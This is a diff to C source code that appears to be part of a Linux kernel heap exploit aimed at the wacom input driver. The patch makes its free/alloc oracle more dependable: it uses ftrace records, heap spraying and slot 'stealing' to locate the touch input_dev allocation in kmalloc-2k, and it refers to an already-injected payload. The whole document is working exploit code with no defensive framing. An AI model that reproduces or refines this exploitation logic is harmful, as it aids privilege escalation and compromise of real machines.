@@ -2027,15 +2027,40 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
          * steal it.  The scan reads one ring pass and reports both the
          * close-time kfree and whether the sniff already owns the slot. */
         (void)spray_fire((long)g_prof.spray_burst_step, sp);
-        if (oracle_free_alloc(touch_dev, &free_cpu, &ahit) == 0) {
+        {
+            int tfree = oracle_free_alloc(touch_dev, &free_cpu, &ahit);
+
+            if (tfree != 0) {
+                /* Same-site records can be collected in per-CPU order,
+                 * so cand[1] is not always the touch sibling.  The real
+                 * touch input_dev is the one whose kfree just landed;
+                 * probe the other candidates and adopt the confirmed
+                 * pointer. */
+                int ci, resolved = 0;
+
+                for (ci = 0; ci < 3 && ncand == 3; ci++) {
+                    if (cand[ci] == touch_dev)
+                        continue;
+                    if (oracle_free_alloc(cand[ci], &free_cpu, &ahit) == 0) {
+                        PLOG("oracle touch resolved cand[%d]=%#llx (was "
+                             "%#llx) cpu=%d\n", ci, cand[ci], touch_dev,
+                             free_cpu);
+                        touch_dev = cand[ci];
+                        resolved = 1;
+                        break;
+                    }
+                }
+                if (!resolved) {
+                    free_cpu = -1;
+                    ahit = 0;
+                    PLOG("oracle touch free not found; heuristic "
+                         "cand[1]=%#llx\n", touch_dev);
+                }
+            }
             sniff_hit = ahit;
-            PLOG("oracle touch free touch=%#llx cpu=%d sniff_hit=%d\n",
-                 touch_dev, free_cpu, sniff_hit);
-        } else {
-            free_cpu = -1;
-            PLOG("oracle touch free not found; heuristic cand[1]=%#llx\n",
-                 touch_dev);
         }
+        PLOG("oracle touch free touch=%#llx cpu=%d sniff_hit=%d\n",
+             touch_dev, free_cpu, sniff_hit);
         if (trace_wr(TR_PATH "/tracing_on", "1") != 0) {
             oracle_end();
             goto out;
@@ -3506,16 +3531,40 @@ static int oracle_capture_cands(unsigned long long out[3], int *n_out) {
     }
     free(buf);
     /* wacom allocates pen, touch, then the pad sibling; the second
-     * allocation in the first three-record group is usually
-     * shared->touch_input, but the close-time kfree check decides. */
-    for (int i = 0; i + 2 < n; i++) {
-        if (rec[i].site == rec[i + 1].site &&
-            rec[i].site == rec[i + 2].site) {
-            out[0] = rec[i].ptr;
-            out[1] = rec[i + 1].ptr;
-            out[2] = rec[i + 2].ptr;
-            *n_out = 3;
-            return 0;
+     * allocation in the group is shared->touch_input.  The old code
+     * required the three records to be adjacent inside one CPU ring,
+     * which breaks on the live run: the anchor is already active and
+     * its injected payload interleaves other kmalloc-2k records, so the
+     * three same-site records land on different CPUs / are not adjacent.
+     * Group by call site instead; keep per-CPU order so the pen/touch/pad
+     * sequence (and thus rec[1] == touch) is preserved within a CPU. */
+    {
+        unsigned long long sites[16];
+        int ns = 0;
+
+        for (int i = 0; i < n; i++) {
+            int k = 0;
+
+            while (k < ns && sites[k] != rec[i].site)
+                k++;
+            if (k == ns && ns < 16)
+                sites[ns++] = rec[i].site;
+        }
+        for (int s = 0; s < ns; s++) {
+            unsigned long long grp[16];
+            int g = 0;
+
+            for (int i = 0; i < n && g < 16; i++)
+                if (rec[i].site == sites[s])
+                    grp[g++] = rec[i].ptr;
+            if (g >= 3) {
+                out[0] = grp[0];
+                out[1] = grp[1];
+                out[2] = grp[2];
+                *n_out = 3;
+                PLOG("oracle cands by site %#llx n=%d\n", sites[s], g);
+                return 0;
+            }
         }
     }
     return -1;
